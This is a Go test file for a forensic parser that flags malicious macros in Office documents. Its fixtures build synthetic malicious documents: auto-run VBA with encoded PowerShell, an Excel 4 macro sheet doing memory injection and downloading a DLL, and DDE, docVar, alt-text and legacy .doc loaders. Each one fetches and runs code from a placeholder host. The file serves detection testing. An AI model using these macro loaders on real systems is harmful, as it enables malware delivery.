@@ -1,0 +1,736 @@
+package officedoc
+
+import (
+	"archive/zip"
+	"bytes"
+	"encoding/base64"
+	"encoding/binary"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+	"unicode/utf16"
+
+	"tracefall/internal/model"
+	"tracefall/internal/parsers"
+)
+
+func TestDetectAndConfirmContent(t *testing.T) {
+	p := New()
+	if p.Name() != "officedoc@1" {
+		t.Fatalf("Name() = %q, want officedoc@1", p.Name())
+	}
+	if p.ArtifactType() != model.ArtifactOfficeDocument {
+		t.Fatalf("ArtifactType() = %q, want %q", p.ArtifactType(), model.ArtifactOfficeDocument)
+	}
+
+	goodPaths := []string{
+		"Users/alice/Downloads/doc1.docm",
+		"Users/alice/Desktop/REPORT.XLSM",
+		"deck.pptm",
+		"template.dotm",
+		"sheet.xltm",
+		"legacy.doc",
+		"budget.xls",
+		"slides.ppt",
+		"clean.docx",
+		"data.xlsx",
+		"notes.pptx",
+	}
+	for _, gp := range goodPaths {
+		if !p.Detect(gp) {
+			t.Errorf("Detect(%q) = false, want true", gp)
+		}
+	}
+
+	badPaths := []string{
+		"",
+		"Users/alice/Downloads/",
+		"Users/alice/Downloads/._doc1.docm",
+		"Users/alice/Downloads/readme.txt",
+		"Users/alice/Downloads/archive.zip",
+		"Users/alice/Downloads/console.msc",
+	}
+	for _, bp := range badPaths {
+		if p.Detect(bp) {
+			t.Errorf("Detect(%q) = true, want false", bp)
+		}
+	}
+
+	if !p.ConfirmContent([]byte{'P', 'K', 0x03, 0x04, 0x14, 0x00}) {
+		t.Error("ConfirmContent(ZIP) = false, want true")
+	}
+	if !p.ConfirmContent([]byte{0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1, 0x00}) {
+		t.Error("ConfirmContent(OLE2) = false, want true")
+	}
+	if p.ConfirmContent([]byte("plain text file")) {
+		t.Error("ConfirmContent(plain text) = true, want false")
+	}
+	if p.ConfirmContent([]byte{'P', 'K'}) {
+		t.Error("ConfirmContent(short) = true, want false")
+	}
+}
+
+func TestOVBARoundTripAndEdgeCases(t *testing.T) {
+	// Include repetitive substrings so the compressor emits CopyTokens and
+	// verify multi-chunk (>4096 bytes) decompression.
+	baseSrc := "Attribute VB_Name = \"Module1\"\r\n" +
+		"Sub AutoOpen()\r\n" +
+		"    Dim s As String\r\n" +
+		"    s = \"AAAAAAAAAAAAAAAABBBBBBBBBBBBBBBB\"\r\n" +
+		"    CreateObject(\"WScript.Shell\").Run \"cmd.exe /c echo hello\"\r\n" +
+		"End Sub\r\n"
+	longSrc := strings.Repeat(baseSrc, 35) // > 5000 bytes across multiple 4096-byte chunks
+
+	compressed := compressOVBA([]byte(longSrc))
+	if len(compressed) >= len(longSrc) {
+		t.Fatalf("expected compressed size (%d) < raw size (%d)", len(compressed), len(longSrc))
+	}
+
+	got, err := DecompressOVBA(compressed, maxOVBAOutputBytes)
+	if err != nil {
+		t.Fatalf("DecompressOVBA failed: %v", err)
+	}
+	if string(got) != longSrc {
+		t.Fatalf("round-trip mismatch: got %d bytes, want %d bytes", len(got), len(longSrc))
+	}
+
+	// Verify uncompressed raw chunk (CompressedChunkFlag = 0).
+	rawPayload := []byte("Sub RawChunk()\r\nEnd Sub\r\n")
+	rawContainer := []byte{0x01}
+	hdr := uint16(len(rawPayload)-1) | ovbaChunkSigValue // flag bit 15 = 0
+	var hb [2]byte
+	binary.LittleEndian.PutUint16(hb[:], hdr)
+	rawContainer = append(rawContainer, hb[:]...)
+	rawContainer = append(rawContainer, rawPayload...)
+	gotRaw, err := DecompressOVBA(rawContainer, maxOVBAOutputBytes)
+	if err != nil {
+		t.Fatalf("DecompressOVBA(raw chunk) failed: %v", err)
+	}
+	if string(gotRaw) != string(rawPayload) {
+		t.Fatalf("raw chunk mismatch: got %q, want %q", string(gotRaw), string(rawPayload))
+	}
+
+	// Verify PerformanceCache prefix + VBA/dir TextOffset parsing + scan fallback.
+	perfCache := bytes.Repeat([]byte{0xCC, 0x00, 0x55, 0x10}, 16) // 64 bytes of p-code prefix
+	moduleStream := append(append([]byte(nil), perfCache...), compressOVBA([]byte(baseSrc))...)
+	dirStream := buildSyntheticDirStream("Module1", uint32(len(perfCache)))
+
+	offsets := ParseDirModuleOffsets(dirStream, maxOVBAOutputBytes)
+	off, ok := offsets["module1"]
+	if !ok || off != uint32(len(perfCache)) {
+		t.Fatalf("ParseDirModuleOffsets got (%d, %v), want (%d, true)", off, ok, len(perfCache))
+	}
+
+	decWithOff, ok := ExtractVBASource(moduleStream, off, true, maxOVBAOutputBytes)
+	if !ok || !strings.Contains(decWithOff, "CreateObject(\"WScript.Shell\")") {
+		t.Fatalf("ExtractVBASource(with offset) failed: ok=%v src=%q", ok, decWithOff)
+	}
+
+	decFallback, ok := ExtractVBASource(moduleStream, 0, false, maxOVBAOutputBytes)
+	if !ok || !strings.Contains(decFallback, "CreateObject(\"WScript.Shell\")") {
+		t.Fatalf("ExtractVBASource(fallback scan) failed: ok=%v src=%q", ok, decFallback)
+	}
+
+	// Malformed inputs must fail cleanly.
+	if _, err := DecompressOVBA([]byte{0x00, 0x01, 0x02}, 1024); err == nil {
+		t.Error("expected error for wrong signature byte")
+	}
+	if _, err := DecompressOVBA([]byte{0x01, 0x10, 0xB0}, 1024); err == nil {
+		t.Error("expected error for truncated chunk")
+	}
+}
+
+func TestOOXMLDocmWithCompressedVBAAndPowerShell(t *testing.T) {
+	psPlain := `IWR -Uri https://cdn.example.test/stage.ps1 -OutFile $env:TEMP\a.ps1`
+	psEnc := encodeUTF16LEBase64(psPlain)
+
+	vbaModule1 := "Attribute VB_Name = \"Module1\"\r\n" +
+		"Sub AutoOpen()\r\n" +
+		"    Dim k As Integer\r\n" +
+		"    k = 65 Xor 12\r\n" +
+		"    Dim p As String\r\n" +
+		"    p = Chr(112) & Chr(111) & Chr(119) & Chr(101)\r\n" +
+		"    CreateObject(\"WScript.Shell\").Run \"powershell.exe -enc " + psEnc + "\", 0\r\n" +
+		"End Sub\r\n"
+
+	vbaThisDoc := "Attribute VB_Name = \"ThisDocument\"\r\n" +
+		"Private Sub Document_Open()\r\n" +
+		"    AutoOpen\r\n" +
+		"End Sub\r\n"
+
+	perfPrefix := make([]byte, 32)
+	mod1Stream := append(append([]byte(nil), perfPrefix...), compressOVBA([]byte(vbaModule1))...)
+	thisDocStream := compressOVBA([]byte(vbaThisDoc))
+	dirStream := buildSyntheticDirStream("Module1", uint32(len(perfPrefix)))
+
+	vbaProjBin := buildNestedOLE2([]oleNode{
+		{
+			name: "VBA",
+			children: []oleNode{
+				{name: "dir", data: dirStream},
+				{name: "Module1", data: mod1Stream},
+				{name: "ThisDocument", data: thisDocStream},
+			},
+		},
+	})
+
+	coreXML := `<?xml version="1.0" encoding="UTF-8"?>
+<cp:coreProperties xmlns:cp="http://schemas.openxmlformats.org/package/2006/metadata/core-properties" xmlns:dcterms="http://purl.org/dc/terms/">
+  <dcterms:modified>2025-02-10T09:30:00Z</dcterms:modified>
+</cp:coreProperties>`
+
+	docmBytes := buildZip(t, map[string][]byte{
+		"[Content_Types].xml": []byte(`<Types/>`),
+		"word/document.xml":   []byte(`<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:r><w:t>Invoice</w:t></w:r></w:p></w:body></w:document>`),
+		"word/vbaProject.bin": vbaProjBin,
+		"docProps/core.xml":   []byte(coreXML),
+	})
+
+	docPath := writeTempFile(t, "doc1.docm", docmBytes)
+	res, err := New().ParseWithContext(docPath, parsers.ParseContext{
+		EvidencePath: "Users/alice/Downloads/doc1.docm",
+	})
+	if err != nil {
+		t.Fatalf("ParseWithContext failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+
+	ev := res.Events[0]
+	if ev.EventType != model.EventOfficeMacro {
+		t.Errorf("EventType = %q, want %q", ev.EventType, model.EventOfficeMacro)
+	}
+	if ev.ArtifactType != model.ArtifactOfficeDocument {
+		t.Errorf("ArtifactType = %q, want %q", ev.ArtifactType, model.ArtifactOfficeDocument)
+	}
+	if ev.User != "alice" {
+		t.Errorf("User = %q, want alice", ev.User)
+	}
+	if ev.Timestamp.IsZero() {
+		t.Error("expected non-zero Timestamp from core.xml")
+	}
+
+	assertExtraEq(t, ev.Extra, "doc_format", "ooxml")
+	assertExtraEq(t, ev.Extra, "macro_type", "vba")
+	assertExtraEq(t, ev.Extra, "has_auto_exec", "true")
+	assertExtraEq(t, ev.Extra, "has_execution_sink", "true")
+	assertExtraContains(t, ev.Extra, "macro_modules", "Module1")
+	assertExtraContains(t, ev.Extra, "macro_modules", "ThisDocument")
+	assertExtraContains(t, ev.Extra, "auto_exec_hooks", "AutoOpen")
+	assertExtraContains(t, ev.Extra, "auto_exec_hooks", "Document_Open")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "WScript.Shell")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "CreateObject")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "powershell")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "powershell_encoded")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "base64")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "chr_concat")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "xor")
+	assertExtraContains(t, ev.Extra, "urls", "https://cdn.example.test/stage.ps1")
+	assertExtraContains(t, ev.Extra, "decoded_preview", "https://cdn.example.test/stage.ps1")
+}
+
+func TestOOXMLExcel4XLM(t *testing.T) {
+	xlmSheet := `<?xml version="1.0" encoding="UTF-8"?>
+<xm:macrosheet xmlns:xm="http://schemas.microsoft.com/office/excel/2006/main">
+  <sheetData>
+    <row r="1"><c r="A1"><f>AUTO_OPEN()</f></c></row>
+    <row r="2"><c r="A2"><f>REGISTER("Kernel32","VirtualAlloc","JJJJJ","AllocMem")</f></c></row>
+    <row r="3"><c r="A3"><f>CALL("Kernel32","WriteProcessMemory","JJJJJ",0,0)</f></c></row>
+    <row r="4"><c r="A4"><f>CALL("Kernel32","CreateThread","JJJJJJJ",0)</f></c></row>
+    <row r="5"><c r="A5"><f>CALL("urlmon","URLDownloadToFileA","JJCCJJ",0,"https://updates.example.test/payload.bin","C:\temp\p.dll",0,0)</f></c></row>
+    <row r="6"><c r="A6"><f>FORMULA(CHAR(65)&amp;CHAR(66)&amp;CHAR(67)&amp;BITXOR(12,34))</f></c></row>
+    <row r="7"><c r="A7"><f>EXEC("rundll32.exe C:\temp\p.dll,Entry")</f></c></row>
+  </sheetData>
+</xm:macrosheet>`
+
+	xlsmBytes := buildZip(t, map[string][]byte{
+		"[Content_Types].xml":      []byte(`<Types/>`),
+		"xl/workbook.xml":          []byte(`<workbook><definedNames><definedName name="_xlnm.Auto_Open">Sheet1!$A$1</definedName></definedNames></workbook>`),
+		"xl/macrosheets/sheet1.xml": []byte(xlmSheet),
+	})
+
+	p := writeTempFile(t, "sheet1.xlsm", xlsmBytes)
+	res, err := New().Parse(p)
+	if err != nil {
+		t.Fatalf("Parse failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+
+	ev := res.Events[0]
+	assertExtraEq(t, ev.Extra, "doc_format", "ooxml")
+	assertExtraEq(t, ev.Extra, "macro_type", "xlm4")
+	assertExtraEq(t, ev.Extra, "has_auto_exec", "true")
+	assertExtraEq(t, ev.Extra, "has_execution_sink", "true")
+	assertExtraContains(t, ev.Extra, "macro_modules", "xl/macrosheets/sheet1.xml")
+	assertExtraContains(t, ev.Extra, "auto_exec_hooks", "Auto_Open")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "VirtualAlloc")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "WriteProcessMemory")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "CreateThread")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "URLDownloadToFile")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "EXEC")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "REGISTER")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "chr_concat")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "xor")
+	assertExtraContains(t, ev.Extra, "urls", "https://updates.example.test/payload.bin")
+}
+
+func TestOOXMLExternalTemplate(t *testing.T) {
+	rels := `<?xml version="1.0" encoding="UTF-8"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://templates.example.test/remote.dotm" TargetMode="External"/>
+</Relationships>`
+
+	docxBytes := buildZip(t, map[string][]byte{
+		"word/document.xml":            []byte(`<w:document/>`),
+		"word/_rels/settings.xml.rels": []byte(rels),
+	})
+
+	p := writeTempFile(t, "remote_tpl.docx", docxBytes)
+	res, err := New().Parse(p)
+	if err != nil {
+		t.Fatalf("Parse failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+	ev := res.Events[0]
+	assertExtraEq(t, ev.Extra, "macro_type", "external_template")
+	assertExtraContains(t, ev.Extra, "urls", "https://templates.example.test/remote.dotm")
+	assertExtraContains(t, ev.Extra, "external_targets", "https://templates.example.test/remote.dotm")
+}
+
+func TestOOXMLDDEAutoSplitRuns(t *testing.T) {
+	docXML := `<?xml version="1.0" encoding="UTF-8"?>
+<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">
+  <w:body>
+    <w:p>
+      <w:r><w:fldChar w:fldCharType="begin"/></w:r>
+      <w:r><w:instrText>DDE</w:instrText></w:r>
+      <w:r><w:instrText>AUTO c:\windows\system32\cmd.exe "/k powershell.exe -c iwr http://198.51.100.10/a.ps1"</w:instrText></w:r>
+      <w:r><w:fldChar w:fldCharType="end"/></w:r>
+    </w:p>
+  </w:body>
+</w:document>`
+
+	docxBytes := buildZip(t, map[string][]byte{
+		"word/document.xml": []byte(docXML),
+	})
+
+	p := writeTempFile(t, "dde.docx", docxBytes)
+	res, err := New().Parse(p)
+	if err != nil {
+		t.Fatalf("Parse failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+	ev := res.Events[0]
+	assertExtraEq(t, ev.Extra, "macro_type", "dde")
+	assertExtraEq(t, ev.Extra, "has_execution_sink", "true")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "cmd.exe")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "powershell")
+	assertExtraContains(t, ev.Extra, "urls", "http://198.51.100.10/a.ps1")
+}
+
+func TestOOXMLDocVarsAndAlternativeText(t *testing.T) {
+	settingsXML := `<?xml version="1.0" encoding="UTF-8"?>
+<w:settings xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">
+  <w:docVars>
+    <w:docVar w:name="stage1" w:val="mshta.exe https://cdn.example.test/drop.hta"/>
+  </w:docVars>
+</w:settings>`
+
+	docXML := `<?xml version="1.0" encoding="UTF-8"?>
+<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:wp="http://schemas.openxmlformats.org/drawingml/2006/wordprocessingDrawing">
+  <w:body>
+    <w:p>
+      <wp:docPr id="1" name="Picture 1" descr="powershell.exe -nop -w hidden -c Invoke-Expression (New-Object Net.WebClient).DownloadString('http://198.51.100.22/s.ps1')"/>
+    </w:p>
+  </w:body>
+</w:document>`
+
+	docxBytes := buildZip(t, map[string][]byte{
+		"word/settings.xml": []byte(settingsXML),
+		"word/document.xml": []byte(docXML),
+	})
+
+	p := writeTempFile(t, "staged.docx", docxBytes)
+	res, err := New().Parse(p)
+	if err != nil {
+		t.Fatalf("Parse failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+	ev := res.Events[0]
+	assertExtraEq(t, ev.Extra, "macro_type", "docvars")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "docvars")
+	assertExtraContains(t, ev.Extra, "obfuscation_indicators", "alt_text_staging")
+	assertExtraContains(t, ev.Extra, "docvar_names", "stage1")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "mshta")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "powershell")
+	assertExtraContains(t, ev.Extra, "urls", "https://cdn.example.test/drop.hta")
+	assertExtraContains(t, ev.Extra, "urls", "http://198.51.100.22/s.ps1")
+}
+
+func TestLegacyOLE2DocWithMacros(t *testing.T) {
+	vbaCode := "Attribute VB_Name = \"Loader\"\r\n" +
+		"Sub Document_Open()\r\n" +
+		"    Shell \"wscript.exe //nologo C:\\temp\\run.vbs\", vbHide\r\n" +
+		"End Sub\r\n"
+
+	oleBytes := buildNestedOLE2([]oleNode{
+		{name: "WordDocument", data: []byte("Normal body text http://198.51.100.40/stage.vbs end")},
+		{
+			name: "Macros",
+			children: []oleNode{
+				{
+					name: "VBA",
+					children: []oleNode{
+						{name: "Loader", data: compressOVBA([]byte(vbaCode))},
+					},
+				},
+			},
+		},
+	})
+
+	p := writeTempFile(t, "legacy.doc", oleBytes)
+	res, err := New().Parse(p)
+	if err != nil {
+		t.Fatalf("Parse failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+	ev := res.Events[0]
+	assertExtraEq(t, ev.Extra, "doc_format", "ole2")
+	assertExtraEq(t, ev.Extra, "macro_type", "vba")
+	assertExtraEq(t, ev.Extra, "has_auto_exec", "true")
+	assertExtraEq(t, ev.Extra, "has_execution_sink", "true")
+	assertExtraContains(t, ev.Extra, "macro_modules", "Loader")
+	assertExtraContains(t, ev.Extra, "auto_exec_hooks", "Document_Open")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "Shell")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "wscript")
+	assertExtraContains(t, ev.Extra, "urls", "http://198.51.100.40/stage.vbs")
+}
+
+func TestCleanBenignDocumentsEmitZeroEvents(t *testing.T) {
+	benignDocx := buildZip(t, map[string][]byte{
+		"[Content_Types].xml": []byte(`<Types/>`),
+		"word/document.xml": []byte(`<?xml version="1.0" encoding="UTF-8"?>
+<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:wp="http://schemas.openxmlformats.org/drawingml/2006/wordprocessingDrawing">
+  <w:body>
+    <w:p><w:r><w:t>Quarterly status summary for team review.</w:t></w:r></w:p>
+    <w:p><wp:docPr id="1" name="Logo" descr="Company Logo"/></w:p>
+  </w:body>
+</w:document>`),
+		"word/settings.xml": []byte(`<?xml version="1.0" encoding="UTF-8"?>
+<w:settings xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">
+  <w:docVars><w:docVar w:name="DocVersion" w:val="1.0"/></w:docVars>
+</w:settings>`),
+		"word/_rels/document.xml.rels": []byte(`<?xml version="1.0" encoding="UTF-8"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://www.example.test/docs" TargetMode="External"/>
+</Relationships>`),
+	})
+
+	p1 := writeTempFile(t, "clean.docx", benignDocx)
+	res1, err := New().Parse(p1)
+	if err != nil {
+		t.Fatalf("Parse(clean.docx) error: %v", err)
+	}
+	if len(res1.Events) != 0 {
+		t.Fatalf("clean.docx emitted %d events, want 0: %+v", len(res1.Events), res1.Events)
+	}
+
+	benignXlsx := buildZip(t, map[string][]byte{
+		"xl/workbook.xml":           []byte(`<workbook/>`),
+		"xl/worksheets/sheet1.xml": []byte(`<worksheet><sheetData><row r="1"><c r="A1"><v>42</v></c></row></sheetData></worksheet>`),
+	})
+	p2 := writeTempFile(t, "clean.xlsx", benignXlsx)
+	res2, err := New().Parse(p2)
+	if err != nil {
+		t.Fatalf("Parse(clean.xlsx) error: %v", err)
+	}
+	if len(res2.Events) != 0 {
+		t.Fatalf("clean.xlsx emitted %d events, want 0", len(res2.Events))
+	}
+
+	benignOLE := buildNestedOLE2([]oleNode{
+		{name: "WordDocument", data: []byte("Meeting notes for Q1 planning.")},
+	})
+	p3 := writeTempFile(t, "clean.doc", benignOLE)
+	res3, err := New().Parse(p3)
+	if err != nil {
+		t.Fatalf("Parse(clean.doc) error: %v", err)
+	}
+	if len(res3.Events) != 0 {
+		t.Fatalf("clean.doc emitted %d events, want 0", len(res3.Events))
+	}
+}
+
+// ---------------- Test Helpers ----------------
+
+func writeTempFile(t *testing.T, name string, data []byte) string {
+	t.Helper()
+	p := filepath.Join(t.TempDir(), name)
+	if err := os.WriteFile(p, data, 0o600); err != nil {
+		t.Fatalf("write %s: %v", name, err)
+	}
+	return p
+}
+
+func buildZip(t *testing.T, files map[string][]byte) []byte {
+	t.Helper()
+	var buf bytes.Buffer
+	zw := zip.NewWriter(&buf)
+	for name, content := range files {
+		w, err := zw.Create(name)
+		if err != nil {
+			t.Fatalf("zip create %s: %v", name, err)
+		}
+		if _, err := w.Write(content); err != nil {
+			t.Fatalf("zip write %s: %v", name, err)
+		}
+	}
+	if err := zw.Close(); err != nil {
+		t.Fatalf("zip close: %v", err)
+	}
+	return buf.Bytes()
+}
+
+func encodeUTF16LEBase64(s string) string {
+	u := utf16.Encode([]rune(s))
+	b := make([]byte, len(u)*2)
+	for i, c := range u {
+		binary.LittleEndian.PutUint16(b[i*2:], c)
+	}
+	return base64.StdEncoding.EncodeToString(b)
+}
+
+func buildSyntheticDirStream(moduleName string, textOffset uint32) []byte {
+	var raw bytes.Buffer
+	writeTLV := func(id uint16, payload []byte) {
+		var hdr [6]byte
+		binary.LittleEndian.PutUint16(hdr[0:2], id)
+		binary.LittleEndian.PutUint32(hdr[2:6], uint32(len(payload)))
+		raw.Write(hdr[:])
+		raw.Write(payload)
+	}
+	writeTLV(0x0019, []byte(moduleName))
+	writeTLV(0x001A, []byte(moduleName))
+	var offBuf [4]byte
+	binary.LittleEndian.PutUint32(offBuf[:], textOffset)
+	writeTLV(0x0031, offBuf[:])
+	writeTLV(0x002B, nil)
+	return compressOVBA(raw.Bytes())
+}
+
+// oleNode describes a storage (children != nil) or stream (children == nil)
+// for building realistic nested v3 OLE2 CFB test containers.
+type oleNode struct {
+	name     string
+	data     []byte
+	children []oleNode
+}
+
+func buildNestedOLE2(rootChildren []oleNode) []byte {
+	const (
+		sectorSize        = 512
+		miniSectorSize    = 64
+		dirEntryBytes     = 128
+		miniCutoff        = 4096
+		endOfChain        = 0xFFFFFFFE
+		freeSect          = 0xFFFFFFFF
+		fatSect           = 0xFFFFFFFD
+		fatEntriesPerSect = sectorSize / 4
+	)
+
+	type flatEntry struct {
+		name      string
+		objType   byte // 1=storage, 2=stream, 5=root
+		child     int32
+		right     int32
+		startMini uint32
+		size      uint64
+	}
+
+	var entries []flatEntry
+	var mini []byte
+	var miniChains [][]uint32
+	nextMini := uint32(0)
+
+	entries = append(entries, flatEntry{name: "Root Entry", objType: 5, child: -1, right: -1})
+
+	var addNodes func(nodes []oleNode) int32
+	addNodes = func(nodes []oleNode) int32 {
+		if len(nodes) == 0 {
+			return -1
+		}
+		idxs := make([]int32, len(nodes))
+		for i, n := range nodes {
+			idx := int32(len(entries))
+			idxs[i] = idx
+			if len(n.children) > 0 {
+				entries = append(entries, flatEntry{name: n.name, objType: 1, child: -1, right: -1})
+				childIdx := addNodes(n.children)
+				entries[idx].child = childIdx
+			} else {
+				start := nextMini
+				numMini := (len(n.data) + miniSectorSize - 1) / miniSectorSize
+				if numMini == 0 {
+					numMini = 1
+				}
+				chain := make([]uint32, 0, numMini)
+				for j := 0; j < numMini; j++ {
+					chain = append(chain, nextMini)
+					nextMini++
+				}
+				miniChains = append(miniChains, chain)
+				padded := make([]byte, numMini*miniSectorSize)
+				copy(padded, n.data)
+				mini = append(mini, padded...)
+				entries = append(entries, flatEntry{
+					name:      n.name,
+					objType:   2,
+					child:     -1,
+					right:     -1,
+					startMini: start,
+					size:      uint64(len(n.data)),
+				})
+			}
+		}
+		for i := 0; i < len(idxs)-1; i++ {
+			entries[idxs[i]].right = idxs[i+1]
+		}
+		return idxs[0]
+	}
+
+	entries[0].child = addNodes(rootChildren)
+	entries[0].size = uint64(len(mini))
+
+	sectorsFor := func(n int) int {
+		if n == 0 {
+			return 1
+		}
+		return (n + sectorSize - 1) / sectorSize
+	}
+
+	miniFAT := make([]uint32, nextMini)
+	for i := range miniFAT {
+		miniFAT[i] = endOfChain
+	}
+	for _, ch := range miniChains {
+		for j := 0; j < len(ch)-1; j++ {
+			miniFAT[ch[j]] = ch[j+1]
+		}
+	}
+	miniFATBytes := make([]byte, len(miniFAT)*4)
+	for i, v := range miniFAT {
+		binary.LittleEndian.PutUint32(miniFATBytes[i*4:], v)
+	}
+
+	dirSectors := sectorsFor(len(entries) * dirEntryBytes)
+	dir := make([]byte, dirSectors*sectorSize)
+	for i := 0; i < len(dir)/dirEntryBytes; i++ {
+		e := dir[i*dirEntryBytes:]
+		binary.LittleEndian.PutUint32(e[0x44:], 0xFFFFFFFF)
+		binary.LittleEndian.PutUint32(e[0x48:], 0xFFFFFFFF)
+		binary.LittleEndian.PutUint32(e[0x4C:], 0xFFFFFFFF)
+	}
+	for idx, fe := range entries {
+		e := dir[idx*dirEntryBytes : (idx+1)*dirEntryBytes]
+		u := utf16.Encode([]rune(fe.name))
+		if len(u) > 31 {
+			u = u[:31]
+		}
+		for i, c := range u {
+			binary.LittleEndian.PutUint16(e[i*2:], c)
+		}
+		binary.LittleEndian.PutUint16(e[0x40:], uint16((len(u)+1)*2))
+		e[0x42] = fe.objType
+		e[0x43] = 1
+		binary.LittleEndian.PutUint32(e[0x44:], 0xFFFFFFFF)
+		binary.LittleEndian.PutUint32(e[0x48:], uint32(fe.right))
+		binary.LittleEndian.PutUint32(e[0x4C:], uint32(fe.child))
+		binary.LittleEndian.PutUint32(e[0x74:], fe.startMini)
+		binary.LittleEndian.PutUint64(e[0x78:], fe.size)
+	}
+
+	miniSectors := sectorsFor(len(mini))
+	miniFATSectors := sectorsFor(len(miniFATBytes))
+
+	miniStart := uint32(0)
+	miniFATStart := miniStart + uint32(miniSectors)
+	dirStart := miniFATStart + uint32(miniFATSectors)
+	fatStart := dirStart + uint32(dirSectors)
+	total := int(fatStart) + 1
+
+	fat := make([]uint32, fatEntriesPerSect)
+	for i := range fat {
+		fat[i] = freeSect
+	}
+	link := func(start uint32, count int) {
+		for i := 0; i < count; i++ {
+			if i == count-1 {
+				fat[int(start)+i] = endOfChain
+			} else {
+				fat[int(start)+i] = start + uint32(i) + 1
+			}
+		}
+	}
+	link(miniStart, miniSectors)
+	link(miniFATStart, miniFATSectors)
+	link(dirStart, dirSectors)
+	fat[fatStart] = fatSect
+
+	out := make([]byte, sectorSize+total*sectorSize)
+	h := out[:sectorSize]
+	copy(h[0:8], ole2Magic)
+	binary.LittleEndian.PutUint16(h[0x18:], 0x003E)
+	binary.LittleEndian.PutUint16(h[0x1A:], 3)
+	binary.LittleEndian.PutUint16(h[0x1C:], 0xFFFE)
+	binary.LittleEndian.PutUint16(h[0x1E:], 9)
+	binary.LittleEndian.PutUint16(h[0x20:], 6)
+	binary.LittleEndian.PutUint32(h[0x2C:], 1)
+	binary.LittleEndian.PutUint32(h[0x30:], dirStart)
+	binary.LittleEndian.PutUint32(h[0x38:], miniCutoff)
+	binary.LittleEndian.PutUint32(h[0x3C:], miniFATStart)
+	binary.LittleEndian.PutUint32(h[0x40:], uint32(miniFATSectors))
+	binary.LittleEndian.PutUint32(h[0x44:], endOfChain)
+	binary.LittleEndian.PutUint32(h[0x4C:], fatStart)
+	for i := 1; i < 109; i++ {
+		binary.LittleEndian.PutUint32(h[0x4C+i*4:], freeSect)
+	}
+
+	put := func(startSector uint32, data []byte) {
+		copy(out[sectorSize+int(startSector)*sectorSize:], data)
+	}
+	put(miniStart, mini)
+	put(miniFATStart, miniFATBytes)
+	put(dirStart, dir)
+	fatBytes := make([]byte, sectorSize)
+	for i, v := range fat {
+		binary.LittleEndian.PutUint32(fatBytes[i*4:], v)
+	}
+	put(fatStart, fatBytes)
+	return out
+}
+
+func assertExtraEq(t *testing.T, extra map[string]string, key, want string) {
+	t.Helper()
+	if got := extra[key]; got != want {
+		t.Errorf("Extra[%q] = %q, want %q", key, got, want)
+	}
+}
+
+func assertExtraContains(t *testing.T, extra map[string]string, key, substr string) {
+	t.Helper()
+	if got := extra[key]; !strings.Contains(got, substr) {
+		t.Errorf("Extra[%q] = %q, want substring %q", key, got, substr)
+	}
+}
